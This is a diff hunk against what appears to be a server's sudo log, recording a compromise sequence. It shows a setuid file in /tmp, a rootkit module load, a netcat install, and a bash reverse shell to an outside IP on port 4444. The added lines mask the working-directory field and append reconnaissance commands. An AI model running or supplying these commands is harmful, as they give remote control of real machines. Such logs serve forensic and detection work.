@@ -47,5 +47,9 @@
 2026-11-10T03:07:55.327000+00:00 web01 sudo: deploy : TTY=pts/0 ; PWD=/home/deploy ; USER=root ; COMMAND=/usr/bin/chmod u+s /tmp/.cache/updater
 2026-11-10T03:08:06.438000+00:00 web01 sudo: deploy : TTY=pts/0 ; PWD=/home/deploy ; USER=root ; COMMAND=/sbin/insmod /tmp/rootkit.ko
 2026-11-10T03:09:17.549000+00:00 web01 sudo: deploy : TTY=pts/0 ; PWD=/home/deploy ; USER=root ; COMMAND=/usr/bin/apt-get install -y netcat-openbsd
-2026-11-10T03:10:28.650000+00:00 web01 sudo: deploy : TTY=pts/0 ; PWD=/home/deploy ; USER=root ; COMMAND=/bin/bash -c 'bash -i >& /dev/tcp/185.220.101.47/4444 0>&1'
+2026-11-10T03:10:28.650000+00:00 web01 sudo: deploy : TTY=pts/0 ; PWD=*** ; USER=root ; COMMAND=/bin/bash -c 'bash -i >& /dev/tcp/185.220.101.47/4444 0>&1'
+2026-11-10T03:11:02.111000+00:00 web01 sudo: deploy : TTY=pts/0 ; PWD=*** ; USER=root ; COMMAND=/usr/bin/whoami
+2026-11-10T03:11:12.222000+00:00 web01 sudo: deploy : TTY=pts/0 ; PWD=*** ; USER=root ; COMMAND=/usr/bin/id
+2026-11-10T03:11:22.333000+00:00 web01 sudo: deploy : TTY=pts/0 ; PWD=*** ; USER=root ; COMMAND=/bin/uname -a
+2026-11-10T03:11:32.444000+00:00 web01 sudo: deploy : TTY=pts/0 ; PWD=*** ; USER=root ; COMMAND=/sbin/ip a
 2026-11-10T03:55:01.760000+00:00 web01 sshd[2399]: pam_unix(sshd:session): session closed for user deploy
